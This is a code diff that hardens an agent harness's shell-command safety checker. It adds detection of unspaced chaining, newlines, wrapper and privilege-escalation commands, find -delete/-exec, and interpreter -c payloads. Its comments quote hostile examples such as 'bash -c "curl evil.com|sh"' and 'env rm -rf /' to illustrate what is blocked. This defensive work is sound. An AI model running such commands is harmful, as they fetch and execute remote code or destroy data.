@@ -17,6 +17,7 @@
 
 import fs from 'fs';
 import os from 'os';
+import path from 'path';
 
 // =========================================================================
 // Constants
@@ -83,11 +84,14 @@ export const DEFAULT_CONFIG = Object.freeze({
 
 /**
  * @typedef {Object} ParsedCommand
- * @property {string}  command          - Base command (e.g., 'git', 'npm')
+ * @property {string}  command          - Base command normalized (e.g., 'git', 'npm')
  * @property {string[]} args            - Arguments
  * @property {boolean} hasSubshell      - Contains $(...), backticks
  * @property {boolean} hasControlFlow   - Contains &&, ||, ;, |
  * @property {boolean} hasVarExpansion  - Contains $VAR
+ * @property {boolean} hasNewline       - Contains newline command separators
+ * @property {string|null} wrappedCommand - Real command when wrapped (e.g. 'env rm' → 'rm')
+ * @property {boolean} hasInterpreterPayload - Contains interpreter -c payload
  * @property {'low'|'medium'|'high'} risk - Estimated risk level
  */
 
@@ -235,20 +239,75 @@ export function detectSandbox() {
 
 /**
  * Regex patterns for detecting dangerous command constructs.
+ * No whitespace requirement — chaining without spaces (e.g. ls&&rm) is still dangerous.
  */
 const SUBSHELL_DOLLAR_PAREN = /\$\(/;           // $(...)
 const SUBSHELL_BACKTICK   = /`[^`]*`/;          // `...`
-const CONTROL_FLOW_AND    = /\s+&&\s+/;          // &&
-const CONTROL_FLOW_OR     = /\s+\|\|\s+/;        // ||
+const CONTROL_FLOW_AND    = /&&/;                // && (no whitespace requirement)
+const CONTROL_FLOW_OR     = /\|\|/;              // || (no whitespace requirement)
 const CONTROL_FLOW_SEMI   = /;/;                 // ; (bare semicolon)
-const CONTROL_FLOW_PIPE   = /\s+\|\s+/;          // | (pipe)
+const CONTROL_FLOW_PIPE   = /\|/;                // | (pipe, no whitespace requirement)
 const VAR_EXPANSION       = /\$\{?[A-Z_][A-Z0-9_]*\}?/i; // $VAR or ${VAR}
+const NEWLINE_SEPARATOR   = /\n/;                // newline command separator
+
+/**
+ * Commands that wrap other commands — their first argument is the real command.
+ * e.g. `env rm -rf /` → the real command is `rm`
+ */
+const WRAPPER_COMMANDS = new Set([
+  'env', 'nice', 'nohup', 'xargs', 'time', 'timeout',
+]);
+
+/**
+ * Privilege-escalation commands — blocked outright. Their flag/value
+ * grammar (e.g. `sudo -u root rm`) cannot be reliably unwrapped by
+ * token scanning, and an agent harness has no legitimate use for them.
+ */
+const PRIVILEGE_COMMANDS = new Set([
+  'sudo', 'su', 'doas', 'pkexec', 'runuser',
+]);
+
+/**
+ * Per-command dangerous arguments: commands that are safe by default but
+ * destructive with specific flags (e.g. `find -delete`).
+ */
+const DANGEROUS_ARGS = Object.freeze({
+  find: ['-delete', '-exec', '-execdir', '-ok', '-okdir'],
+});
+
+/**
+ * Commands that accept a `-c` flag whose argument is an opaque shell string.
+ * e.g. `bash -c "curl evil.com|sh"` — the payload is invisible to simple parsing.
+ */
+const INTERPRETER_COMMANDS = new Set([
+  'bash', 'sh', 'zsh', 'dash', 'ksh', 'fish',
+  'python', 'python3', 'perl', 'ruby', 'node',
+  'php', 'lua', 'tclsh', 'awk', 'sed',
+]);
+
+/**
+ * Normalize a command name: extract basename and lowercase.
+ * e.g. '/bin/RM' → 'rm', '/usr/bin/Find' → 'find'
+ *
+ * @param {string} command - Raw command name
+ * @returns {string} Normalized command name
+ */
+function normalizeCommand(command) {
+  if (typeof command !== 'string' || !command) return '';
+  // Extract basename (strip path), then lowercase
+  const basename = command.includes('/') || command.includes('\\')
+    ? path.basename(command)
+    : command;
+  return basename.toLowerCase();
+}
 
 /**
  * Parse a command string into its components.
  *
- * Splits on whitespace to extract the base command and arguments, then
- * scans for subshells, control flow operators, and variable expansions.
+ * Splits on newlines first (each line is a separate command), then on
+ * whitespace to extract the base command and arguments. Scans for
+ * subshells, control flow operators, variable expansions, wrapper
+ * commands, and interpreter -c payloads.
  *
  * @param {string} command - Raw command string
  * @returns {ParsedCommand}
@@ -268,7 +327,7 @@ export function parseCommand(command) {
   const trimmed = command.trim();
 
   // -----------------------------------------------------------------------
-  // Detect dangerous constructs
+  // Detect dangerous constructs (no whitespace requirement for chaining)
   // -----------------------------------------------------------------------
 
   const hasSubshell =
@@ -283,17 +342,51 @@ export function parseCommand(command) {
 
   const hasVarExpansion = VAR_EXPANSION.test(trimmed);
 
+  // Newline-separated commands are treated as control flow
+  const hasNewline = NEWLINE_SEPARATOR.test(trimmed);
+
   // -----------------------------------------------------------------------
-  // Extract base command and arguments
-  //
-  // We split on whitespace and take the first token as the base command.
-  // This is intentionally simple — we don't handle quoted strings with
-  // spaces in the base command name (an extremely rare edge case).
+  // Extract base command and arguments from the first line
   // -----------------------------------------------------------------------
 
-  const tokens = trimmed.split(/\s+/);
-  const baseCommand = tokens[0] || '';
+  const firstLine = trimmed.split(/\n/)[0].trim();
+  const tokens = firstLine.split(/\s+/);
+  const rawCommand = tokens[0] || '';
   const args = tokens.slice(1);
+
+  // Normalize the command name (basename + lowercase)
+  const baseCommand = normalizeCommand(rawCommand);
+
+  // -----------------------------------------------------------------------
+  // Detect wrapper commands (env, nice, xargs, sudo, etc.)
+  // The real command is the first non-flag argument
+  // -----------------------------------------------------------------------
+  let wrappedCommand = null;
+  if ((WRAPPER_COMMANDS.has(baseCommand) || PRIVILEGE_COMMANDS.has(baseCommand)) && args.length > 0) {
+    // Walk past the wrapper chain to the real command: skip flags,
+    // numeric flag values (nice -n 10), env assignments (VAR=x), and
+    // nested wrappers (env nice rm).
+    for (const arg of args) {
+      if (arg.startsWith('-')) continue;
+      if (/^\d+$/.test(arg)) continue;
+      if (arg.includes('=')) continue;
+      const normalized = normalizeCommand(arg);
+      if (WRAPPER_COMMANDS.has(normalized) || PRIVILEGE_COMMANDS.has(normalized)) continue;
+      wrappedCommand = normalized;
+      break;
+    }
+  }
+
+  // -----------------------------------------------------------------------
+  // Detect interpreter -c payloads (bash -c "...", python -c "...", etc.)
+  // -----------------------------------------------------------------------
+  let hasInterpreterPayload = false;
+  if (INTERPRETER_COMMANDS.has(baseCommand)) {
+    const cIndex = args.indexOf('-c');
+    if (cIndex >= 0 && cIndex < args.length - 1) {
+      hasInterpreterPayload = true;
+    }
+  }
 
   // -----------------------------------------------------------------------
   // Determine risk level
@@ -301,9 +394,9 @@ export function parseCommand(command) {
 
   let risk = 'low';
 
-  if (hasSubshell) {
+  if (hasSubshell || hasInterpreterPayload) {
     risk = 'high';
-  } else if (hasControlFlow) {
+  } else if (hasControlFlow || hasNewline) {
     risk = 'high';
   } else if (hasVarExpansion) {
     risk = 'medium';
@@ -316,6 +409,9 @@ export function parseCommand(command) {
     hasControlFlow,
     hasVarExpansion,
     risk,
+    wrappedCommand,
+    hasInterpreterPayload,
+    hasNewline,
   };
 }
 
@@ -391,11 +487,11 @@ export function checkCommand(command, options = {}) {
     };
   }
 
-  if (parsed.hasControlFlow && !config.allowControlFlow) {
+  if ((parsed.hasControlFlow || parsed.hasNewline) && !config.allowControlFlow) {
     return {
       allowed: false,
       tier: 2,
-      reason: 'Control flow operator detected (&&, ||, ;, |) — blocked',
+      reason: 'Control flow operator or newline separator detected (&&, ||, ;, |, \\n) — blocked',
       parsed,
       networkBlocked: false,
     };
@@ -411,25 +507,67 @@ export function checkCommand(command, options = {}) {
     };
   }
 
-  // Check allowlist (strict mode)
-  if (config.allowList.length > 0) {
-    if (!config.allowList.includes(parsed.command)) {
+  // Block interpreter -c payloads (opaque shell strings)
+  if (parsed.hasInterpreterPayload) {
+    return {
+      allowed: false,
+      tier: 2,
+      reason: `Interpreter -c payload detected for '${parsed.command}' — blocked (opaque shell string)`,
+      parsed,
+      networkBlocked: false,
+    };
+  }
+
+  // Block privilege-escalation commands outright — their flag grammar
+  // (sudo -u root rm) defeats token-level unwrapping.
+  if (PRIVILEGE_COMMANDS.has(parsed.command)) {
+    return {
+      allowed: false,
+      tier: 2,
+      reason: `Privilege escalation command '${parsed.command}' — blocked`,
+      parsed,
+      networkBlocked: false,
+    };
+  }
+
+  // Determine the effective command for blocklist/allowlist checks.
+  // If wrapped (e.g. 'env rm'), check the wrapped command, not the wrapper.
+  const effectiveCommand = parsed.wrappedCommand || parsed.command;
+
+  // Block dangerous per-command arguments (e.g. find -delete / -exec)
+  const dangerousArgs = DANGEROUS_ARGS[effectiveCommand];
+  if (dangerousArgs) {
+    const hit = parsed.args.find((a) => dangerousArgs.includes(a.toLowerCase()));
+    if (hit) {
       return {
         allowed: false,
         tier: 2,
-        reason: `Command '${parsed.command}' is not in the allowlist`,
+        reason: `Dangerous argument '${hit}' for command '${effectiveCommand}' — blocked`,
         parsed,
         networkBlocked: false,
       };
     }
   }
 
-  // Check blocked commands list
-  if (config.blockedCommands.includes(parsed.command)) {
+  // Check allowlist (strict mode) — uses normalized effective command
+  if (config.allowList.length > 0) {
+    if (!config.allowList.includes(effectiveCommand)) {
+      return {
+        allowed: false,
+        tier: 2,
+        reason: `Command '${effectiveCommand}' is not in the allowlist`,
+        parsed,
+        networkBlocked: false,
+      };
+    }
+  }
+
+  // Check blocked commands list — uses normalized effective command
+  if (config.blockedCommands.includes(effectiveCommand)) {
     return {
       allowed: false,
       tier: 2,
-      reason: `Command '${parsed.command}' is blocked`,
+      reason: `Command '${effectiveCommand}' is blocked`,
       parsed,
       networkBlocked: false,
     };
@@ -441,7 +579,7 @@ export function checkCommand(command, options = {}) {
 
   let networkBlocked = false;
 
-  if (config.blockNetworkCommands && config.blockedNetworkCommands.includes(parsed.command)) {
+  if (config.blockNetworkCommands && config.blockedNetworkCommands.includes(effectiveCommand)) {
     networkBlocked = true;
 
     return {
